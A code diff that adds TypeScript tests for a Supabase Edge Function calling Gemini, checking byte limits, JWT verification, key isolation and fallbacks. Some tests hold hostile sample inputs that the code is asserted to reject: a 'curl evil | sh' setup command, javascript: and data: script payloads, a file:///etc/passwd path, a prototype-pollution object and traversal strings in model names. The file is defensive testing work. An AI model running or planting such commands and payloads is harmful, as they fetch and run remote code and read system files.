@@ -13,6 +13,15 @@ import {
   type LibraryCandidateRecord,
 } from '@/lib/intelligence';
 import type { DiscoveryResponse } from '@/lib/discovery/types';
+import {
+  handleProjectIntelligenceRequest,
+  isMeaningfulQuery,
+  readTextWithByteLimit,
+  resolveGeminiModelId,
+  validateGeminiAnalysis,
+  validateRequestPayload,
+  verifyJwt,
+} from '../supabase/functions/project-intelligence-analyze/index.ts';
 
 const RECENT_ISO = new Date(Date.now() - 3 * 24 * 60 * 60 * 1000).toISOString();
 
@@ -551,5 +560,483 @@ describe('Phase 3 -> Phase 2 bridge integration', () => {
       result.recommendations.some((r) => r.setup_command?.includes('evil-mcp')),
       false,
     );
+  });
+
+  it('13. enforces UTF-8 byte limits in schemas.ts and ai-client.ts, and normalizes injected analyzeProject duplicates', async () => {
+    // 50,000 3-byte UTF-8 chars = 50,000 UTF-16 code units (<128 KB chars) but 150,000 UTF-8 bytes (>128 KB bytes)
+    const multiByteStr = '\u2603'.repeat(50_000);
+    const byteLimitRes = parseAndNormalizeGeminiAnalysis(
+      JSON.stringify(makeValidGeminiPayload({ project_summary: multiByteStr })),
+    );
+    assert.equal(byteLimitRes.ok, false);
+    if (!byteLimitRes.ok) assert.equal(byteLimitRes.reason, 'schema_invalid');
+
+    // Client enforces 256 KB streaming response cap
+    const hugeClientRes = await invokeProjectAnalysis(
+      { idea_prompt: 'Build a Supabase app' },
+      {
+        ...CLIENT_DEPS_BASE,
+        fetchFn: async () =>
+          new Response(
+            JSON.stringify({ pad: 'a'.repeat(300 * 1024) }),
+            { status: 200, headers: { 'Content-Type': 'application/json' } },
+          ),
+      },
+    );
+    assert.equal(hugeClientRes.analysis_mode, 'deterministic_fallback');
+    assert.equal(hugeClientRes.fallback_reason, 'schema_invalid');
+
+    // Bridge normalizes duplicate capabilities even when injected via analyzeProject
+    const dupPayload = makeValidGeminiPayload({
+      required_capabilities: [
+        {
+          id: 'db-mcp-a',
+          label: 'PostgreSQL MCP Integration',
+          bucket: 'mcp',
+          priority: 'optional',
+          origin: 'assumption',
+          match_terms: ['postgres'],
+          required_evidence_terms: ['postgres'],
+          reason: 'Short',
+        },
+        {
+          id: 'db-mcp-b',
+          label: 'postgresql   mcp integration',
+          bucket: 'mcp',
+          priority: 'required',
+          origin: 'user_provided',
+          match_terms: ['supabase', 'mcp'],
+          required_evidence_terms: ['supabase'],
+          reason: 'Longer explicit database inspection reason.',
+        },
+      ],
+    }) as unknown as AiProjectAnalysis;
+    const bridge = await runProjectIntelligenceWithAi(
+      { idea_prompt: 'Build a Supabase PostgreSQL app with MCP' },
+      {
+        getLibraryResources: async () => [makeLibrarySupa()],
+        getEcosystemTools: async () => [makeRegistrySupa()],
+      },
+      {
+        analyzeProject: async () => ({
+          analysis_mode: 'gemini',
+          model_id: 'gemini-2.5-flash',
+          analysis: dupPayload,
+          fallback_reason: null,
+          message: null,
+          analyzed_at: RECENT_ISO,
+        }),
+      },
+    );
+    assert.equal(bridge.analysis_mode, 'gemini');
+    assert.equal(bridge.ai_analysis.required_capabilities.length, 1);
+    assert.equal(bridge.ai_analysis.required_capabilities[0].priority, 'required');
+  });
+});
+
+describe('Phase 3 Edge Function direct validator & runtime tests', () => {
+  const EDGE_ENV = {
+    SUPABASE_URL: 'https://proj.supabase.co',
+    SUPABASE_ANON_KEY: 'sb_publishable_test_key',
+    GEMINI_API_KEY: 'AIza-secret-never-leak',
+    GEMINI_MODEL: 'gemini-2.5-flash',
+  };
+
+  function makeEnv(overrides: Record<string, string | undefined> = {}) {
+    const merged: Record<string, string | undefined> = { ...EDGE_ENV, ...overrides };
+    return (key: string) => merged[key];
+  }
+
+  it('validates GEMINI_MODEL safely and rejects traversal, injection, uppercase, and oversized names', () => {
+    assert.equal(resolveGeminiModelId(undefined), 'gemini-2.5-flash');
+    assert.equal(resolveGeminiModelId('gemini-2.5-flash-lite'), 'gemini-2.5-flash-lite');
+    assert.equal(resolveGeminiModelId('gemini-2.0-flash-001'), 'gemini-2.0-flash-001');
+    for (const bad of [
+      'gemini-..',
+      'gemini-../other',
+      'gemini-2.5..flash',
+      'gemini-2.5-',
+      'gemini-.flash',
+      'gemini-2.5?key=evil',
+      'gemini-2.5#frag',
+      'GEMINI-2.5-FLASH',
+      'gpt-4o',
+      `gemini-${'a'.repeat(80)}`,
+    ]) {
+      assert.equal(resolveGeminiModelId(bad), 'gemini-2.5-flash', `Expected fallback for model: ${bad}`);
+    }
+  });
+
+  it('rejects unsafe schemes, URLs, control chars, and stopword-only strings in isMeaningfulQuery', () => {
+    assert.equal(isMeaningfulQuery('supabase postgresql mcp server'), true);
+    assert.equal(isMeaningfulQuery('c++ async parser'), true);
+    for (const bad of [
+      '',
+      'a',
+      'the and for app',
+      'https://evil.example/repo',
+      'http://evil.example',
+      'ftp://evil.example/file',
+      'javascript:alert(1)',
+      'data:text/html,<script>alert(1)</script>',
+      'file:///etc/passwd',
+      'vbscript:msgbox(1)',
+      'www.example.com mcp',
+      'postgres\u0000mcp',
+      'x'.repeat(201),
+    ]) {
+      assert.equal(isMeaningfulQuery(bad), false, `Expected rejected query: ${bad}`);
+    }
+  });
+
+  it('validates Edge Function request payloads strictly instead of silently truncating', () => {
+    assert.ok(validateRequestPayload({ idea_prompt: 'Build a React dashboard' }));
+    assert.equal(validateRequestPayload(null), null);
+    assert.equal(validateRequestPayload([]), null);
+    assert.equal(validateRequestPayload({ idea_prompt: '   ' }), null);
+    assert.equal(validateRequestPayload({ idea_prompt: 'a'.repeat(2001) }), null);
+    assert.equal(validateRequestPayload({ idea_prompt: 'ok', preferred_agents: ['antigravity', 'antigravity'] }), null);
+    assert.equal(validateRequestPayload({ idea_prompt: 'ok', preferred_agents: ['copilot'] }), null);
+    assert.equal(validateRequestPayload({ idea_prompt: 'ok', project_context: { title: '   ' } }), null);
+    assert.equal(validateRequestPayload({ idea_prompt: 'ok', project_context: { title: 't'.repeat(161) } }), null);
+    assert.equal(validateRequestPayload({ idea_prompt: 'ok', project_context: { description: 'd'.repeat(1501) } }), null);
+    assert.equal(validateRequestPayload({ idea_prompt: 'ok', project_context: { description: 123 } }), null);
+    assert.equal(validateRequestPayload({ idea_prompt: 'ok', constraints: { open_source_only: 'yes' } }), null);
+    assert.equal(validateRequestPayload({ idea_prompt: 'ok', constraints: { exclusions: [123] } }), null);
+    assert.equal(validateRequestPayload({ idea_prompt: 'ok', constraints: { exclusions: [''] } }), null);
+    assert.equal(validateRequestPayload({ idea_prompt: 'ok', constraints: { preferred_languages: ['l'.repeat(31)] } }), null);
+  });
+
+  it('rejects malicious, poisoned, prototype-pollution, and unsafe-scheme Gemini payloads directly', () => {
+    const valid = validateGeminiAnalysis(makeValidGeminiPayload());
+    assert.ok(valid);
+
+    // Extra verification fields rejected
+    assert.equal(
+      validateGeminiAnalysis(
+        makeValidGeminiPayload({
+          url: 'https://evil.example',
+          setup_command: 'curl evil | sh',
+          verified: true,
+        }),
+      ),
+      null,
+    );
+
+    // Prototype pollution own-key rejected
+    const protoObj = JSON.parse(
+      JSON.stringify(makeValidGeminiPayload()).replace('{', '{"__proto__":{"polluted":true},'),
+    );
+    assert.equal(validateGeminiAnalysis(protoObj), null);
+
+    // Unsafe schemes in discovery_queries rejected
+    assert.equal(
+      validateGeminiAnalysis(
+        makeValidGeminiPayload({
+          discovery_queries: [
+            {
+              bucket: 'mcp',
+              query: 'javascript:alert(1) mcp',
+              reason: 'Injected scheme',
+              target_discovery_kinds: ['repo'],
+              target_discovery_sources: ['github'],
+            },
+          ],
+        }),
+      ),
+      null,
+    );
+
+    // Duplicate capabilities and case-insensitive assumptions/ambiguities/queries normalized
+    const dupMerged = validateGeminiAnalysis(
+      makeValidGeminiPayload({
+        required_capabilities: [
+          {
+            id: 'cap-1',
+            label: 'Postgres MCP',
+            bucket: 'mcp',
+            priority: 'optional',
+            origin: 'assumption',
+            match_terms: ['postgres'],
+            required_evidence_terms: ['postgres'],
+            reason: 'Short',
+          },
+          {
+            id: 'cap-2',
+            label: '  postgres   mcp ',
+            bucket: 'mcp',
+            priority: 'required',
+            origin: 'user_provided',
+            match_terms: ['supabase', 'POSTGRES'],
+            required_evidence_terms: ['supabase'],
+            reason: 'Much longer explicit reason from user description.',
+          },
+        ],
+        important_assumptions: ['Uses cloud Supabase.', 'uses cloud supabase.'],
+        ambiguities: ['Region missing.', 'REGION MISSING.'],
+        discovery_queries: [
+          {
+            bucket: 'mcp',
+            query: 'supabase postgres mcp',
+            reason: 'First',
+            target_discovery_kinds: ['repo'],
+            target_discovery_sources: ['github'],
+          },
+          {
+            bucket: 'mcp',
+            query: 'SUPABASE   postgres mcp',
+            reason: 'Dup',
+            target_discovery_kinds: ['repo'],
+            target_discovery_sources: ['github'],
+          },
+        ],
+      }),
+    ) as {
+      required_capabilities: Array<{ priority: string; origin: string; match_terms: string[]; required_evidence_terms: string[] }>;
+      important_assumptions: string[];
+      ambiguities: string[];
+      discovery_queries: Array<{ query: string }>;
+    } | null;
+
+    assert.ok(dupMerged);
+    assert.equal(dupMerged.required_capabilities.length, 1);
+    assert.equal(dupMerged.required_capabilities[0].priority, 'required');
+    assert.equal(dupMerged.required_capabilities[0].origin, 'user_provided');
+    assert.deepEqual(dupMerged.required_capabilities[0].match_terms, ['postgres', 'supabase']);
+    assert.deepEqual(dupMerged.required_capabilities[0].required_evidence_terms, ['postgres', 'supabase']);
+    assert.equal(dupMerged.important_assumptions.length, 1);
+    assert.equal(dupMerged.ambiguities.length, 1);
+    assert.equal(dupMerged.discovery_queries.length, 1);
+  });
+
+  it('verifies JWT fail-closed behavior and checks both apikey and Authorization headers', async () => {
+    // Missing SUPABASE_URL / SUPABASE_ANON_KEY fails closed with 500 missing_config
+    const missingEnv = await verifyJwt(
+      new Request('https://fn.test', { headers: { Authorization: 'Bearer abc.def.ghi' } }),
+      { getEnv: () => undefined },
+    );
+    assert.equal(missingEnv.ok, false);
+    if (!missingEnv.ok) {
+      assert.equal(missingEnv.status, 500);
+      assert.equal(missingEnv.reason, 'missing_config');
+    }
+
+    // Missing / malformed / whitespace tokens fail closed with 401 before fetch
+    let fetchCalls = 0;
+    const countFetch: typeof fetch = async () => {
+      fetchCalls += 1;
+      return new Response('{}', { status: 401 });
+    };
+    for (const header of [null, 'Basic abc', 'Bearer ', 'Bearer bad token']) {
+      const req = new Request('https://fn.test', {
+        headers: header ? { Authorization: header } : {},
+      });
+      const res = await verifyJwt(req, { getEnv: makeEnv(), fetchFn: countFetch });
+      assert.equal(res.ok, false);
+      if (!res.ok) assert.equal(res.status, 401);
+    }
+    const ctrlTokenRes = await verifyJwt(
+      { headers: new Map([['Authorization', 'Bearer tok\nen']]) } as unknown as Request,
+      { getEnv: makeEnv(), fetchFn: countFetch },
+    );
+    assert.equal(ctrlTokenRes.ok, false);
+    if (!ctrlTokenRes.ok) assert.equal(ctrlTokenRes.status, 401);
+    assert.equal(fetchCalls, 0);
+
+    // Captures exact Auth headers and rejects missing user.id or HTTP 401
+    let seenHeaders: Headers | null = null;
+    const validRes = await verifyJwt(
+      new Request('https://fn.test', { headers: { Authorization: 'Bearer valid.jwt.token' } }),
+      {
+        getEnv: makeEnv(),
+        fetchFn: async (url, init) => {
+          assert.equal(String(url), 'https://proj.supabase.co/auth/v1/user');
+          seenHeaders = new Headers(init?.headers);
+          return new Response(JSON.stringify({ id: 'user-uuid-123' }), { status: 200 });
+        },
+      },
+    );
+    assert.equal(validRes.ok, true);
+    assert.equal(seenHeaders!.get('apikey'), EDGE_ENV.SUPABASE_ANON_KEY);
+    assert.equal(seenHeaders!.get('Authorization'), 'Bearer valid.jwt.token');
+
+    const noIdRes = await verifyJwt(
+      new Request('https://fn.test', { headers: { Authorization: 'Bearer valid.jwt.token' } }),
+      {
+        getEnv: makeEnv(),
+        fetchFn: async () => new Response(JSON.stringify({ email: 'a@b.com' }), { status: 200 }),
+      },
+    );
+    assert.equal(noIdRes.ok, false);
+    if (!noIdRes.ok) assert.equal(noIdRes.status, 401);
+  });
+
+  it('handles CORS, streaming byte limits, secrets isolation, responseSchema, and fallbacks end-to-end', async () => {
+    // OPTIONS preflight
+    const optRes = await handleProjectIntelligenceRequest(
+      new Request('https://fn.test', { method: 'OPTIONS' }),
+      { getEnv: makeEnv() },
+    );
+    assert.equal(optRes.status, 200);
+    assert.ok(optRes.headers.get('Access-Control-Allow-Headers')?.includes('authorization'));
+    assert.ok(optRes.headers.get('Access-Control-Allow-Headers')?.includes('apikey'));
+    assert.ok(optRes.headers.get('Access-Control-Allow-Methods')?.includes('POST'));
+
+    // Non-POST rejected
+    const getRes = await handleProjectIntelligenceRequest(
+      new Request('https://fn.test', { method: 'GET' }),
+      { getEnv: makeEnv() },
+    );
+    assert.equal(getRes.status, 405);
+
+    // Missing server auth config returns 500 with missing_config + CORS headers
+    const noAuthCfg = await handleProjectIntelligenceRequest(
+      new Request('https://fn.test', { method: 'POST', body: '{}' }),
+      { getEnv: () => undefined },
+    );
+    assert.equal(noAuthCfg.status, 500);
+    assert.ok(noAuthCfg.headers.get('Access-Control-Allow-Origin'));
+    const noAuthBody = (await noAuthCfg.json()) as { fallback_reason: string };
+    assert.equal(noAuthBody.fallback_reason, 'missing_config');
+
+    // Oversized streaming request without Content-Length returns 413
+    const hugeStream = new ReadableStream<Uint8Array>({
+      start(controller) {
+        controller.enqueue(new TextEncoder().encode('{"idea_prompt":"' + 'x'.repeat(17 * 1024) + '"}'));
+        controller.close();
+      },
+    });
+    const oversizedReq = new Request('https://fn.test', {
+      method: 'POST',
+      headers: { Authorization: 'Bearer valid.jwt.token', 'Content-Type': 'application/json' },
+      body: hugeStream,
+      duplex: 'half',
+    } as RequestInit);
+    const oversizedRes = await handleProjectIntelligenceRequest(oversizedReq, {
+      getEnv: makeEnv(),
+      fetchFn: async () => new Response(JSON.stringify({ id: 'u1' }), { status: 200 }),
+    });
+    assert.equal(oversizedRes.status, 413);
+
+    // Direct streaming multi-byte UTF-8 byte cap check
+    await assert.rejects(
+      () =>
+        readTextWithByteLimit(
+          new ReadableStream<Uint8Array>({
+            start(controller) {
+              controller.enqueue(new TextEncoder().encode('\u2603'.repeat(6000)));
+              controller.close();
+            },
+          }),
+          16 * 1024,
+        ),
+    );
+
+    // Missing GEMINI_API_KEY -> deterministic_fallback (missing_config)
+    const noKeyRes = await handleProjectIntelligenceRequest(
+      new Request('https://fn.test', {
+        method: 'POST',
+        headers: { Authorization: 'Bearer valid.jwt.token', 'Content-Type': 'application/json' },
+        body: JSON.stringify({ idea_prompt: 'Build a Supabase app' }),
+      }),
+      {
+        getEnv: makeEnv({ GEMINI_API_KEY: undefined }),
+        fetchFn: async () => new Response(JSON.stringify({ id: 'u1' }), { status: 200 }),
+      },
+    );
+    assert.equal(noKeyRes.status, 200);
+    assert.equal(((await noKeyRes.json()) as { fallback_reason: string }).fallback_reason, 'missing_config');
+
+    // Valid Gemini request: key ONLY in X-goog-api-key header, responseSchema (not responseJsonSchema), no key leak
+    let geminiUrl = '';
+    let geminiHeaders: Headers | null = null;
+    let geminiSentBody: { generationConfig?: Record<string, unknown> } = {};
+    const okRes = await handleProjectIntelligenceRequest(
+      new Request('https://fn.test', {
+        method: 'POST',
+        headers: { Authorization: 'Bearer valid.jwt.token', 'Content-Type': 'application/json' },
+        body: JSON.stringify({ idea_prompt: 'Build a Supabase PostgreSQL app with MCP' }),
+      }),
+      {
+        getEnv: makeEnv(),
+        fetchFn: async (url, init) => {
+          const u = String(url);
+          if (u.endsWith('/auth/v1/user')) {
+            return new Response(JSON.stringify({ id: 'u1' }), { status: 200 });
+          }
+          geminiUrl = u;
+          geminiHeaders = new Headers(init?.headers);
+          geminiSentBody = JSON.parse(String(init?.body ?? '{}'));
+          return new Response(
+            JSON.stringify({
+              candidates: [{ content: { parts: [{ text: JSON.stringify(makeValidGeminiPayload()) }] } }],
+            }),
+            { status: 200, headers: { 'Content-Type': 'application/json' } },
+          );
+        },
+      },
+    );
+    assert.equal(okRes.status, 200);
+    assert.equal(geminiUrl, 'https://generativelanguage.googleapis.com/v1beta/models/gemini-2.5-flash:generateContent');
+    assert.equal(geminiUrl.includes(EDGE_ENV.GEMINI_API_KEY), false);
+    assert.equal(geminiHeaders!.get('X-goog-api-key'), EDGE_ENV.GEMINI_API_KEY);
+    assert.ok(geminiSentBody.generationConfig?.responseSchema);
+    assert.equal(geminiSentBody.generationConfig?.responseJsonSchema, undefined);
+    const okText = await okRes.text();
+    assert.equal(okText.includes(EDGE_ENV.GEMINI_API_KEY), false);
+    assert.equal(okText.includes('valid.jwt.token'), false);
+    const okJson = JSON.parse(okText) as { analysis_mode: string; model_id: string };
+    assert.equal(okJson.analysis_mode, 'gemini');
+    assert.equal(okJson.model_id, 'gemini-2.5-flash');
+
+    // Gemini 429, timeout, and oversized response all fall back cleanly
+    for (const scenario of ['rate_limited', 'timeout', 'oversized'] as const) {
+      const fbRes = await handleProjectIntelligenceRequest(
+        new Request('https://fn.test', {
+          method: 'POST',
+          headers: { Authorization: 'Bearer valid.jwt.token', 'Content-Type': 'application/json' },
+          body: JSON.stringify({ idea_prompt: 'Build a Supabase app' }),
+        }),
+        {
+          getEnv: makeEnv(),
+          geminiTimeoutMs: 20,
+          fetchFn: async (url, init) => {
+            if (String(url).endsWith('/auth/v1/user')) {
+              return new Response(JSON.stringify({ id: 'u1' }), { status: 200 });
+            }
+            if (scenario === 'rate_limited') {
+              return new Response('{}', { status: 429 });
+            }
+            if (scenario === 'timeout') {
+              return new Promise<Response>((_resolve, reject) => {
+                init?.signal?.addEventListener('abort', () => {
+                  const err = new Error('aborted');
+                  err.name = 'AbortError';
+                  reject(err);
+                });
+              });
+            }
+            return new Response(
+              new ReadableStream<Uint8Array>({
+                start(controller) {
+                  controller.enqueue(new TextEncoder().encode('\u2603'.repeat(50_000)));
+                  controller.close();
+                },
+              }),
+              { status: 200 },
+            );
+          },
+        },
+      );
+      assert.equal(fbRes.status, 200);
+      const fbJson = (await fbRes.json()) as {
+        analysis_mode: string;
+        model_id: string | null;
+        fallback_reason: string;
+      };
+      assert.equal(fbJson.analysis_mode, 'deterministic_fallback');
+      assert.equal(fbJson.model_id, null);
+      assert.equal(fbJson.fallback_reason, scenario === 'oversized' ? 'schema_invalid' : scenario);
+    }
   });
 });
